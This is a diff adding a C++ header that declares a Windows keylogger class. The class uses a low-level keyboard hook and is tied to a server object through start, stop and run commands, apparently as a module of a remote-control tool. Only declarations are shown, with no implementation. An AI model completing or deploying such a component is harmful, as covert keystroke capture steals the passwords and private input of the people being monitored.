@@ -1,0 +1,28 @@
+#pragma once    
+#define WIN32_LEAN_AND_MEAN
+#include <winsock2.h>
+#include <windows.h>
+#include <atomic>
+#include <string>
+#include <iostream>
+
+#include "common/iprocess.hpp"
+
+class Server; // Forward declaration
+class KeyLogger : public IProcess {
+    Server* m_server;
+    std::atomic<bool> m_running;
+
+    HHOOK m_hook;
+    static KeyLogger* m_instance;
+public:
+    KeyLogger(Server* sesver);
+    ~KeyLogger();
+public:
+    void start(const std::string& sub_action, const std::vector<std::string>& args) override;
+    void stop(const std::string& sub_action, const std::vector<std::string>& args) override;
+    void run(const std::string& sub_action, const std::vector<std::string>& args) override;
+private:
+    static void log_keystroke(int key);
+    static LRESULT CALLBACK keyboard_proc(int nCode, WPARAM wParam, LPARAM lParam);
+};
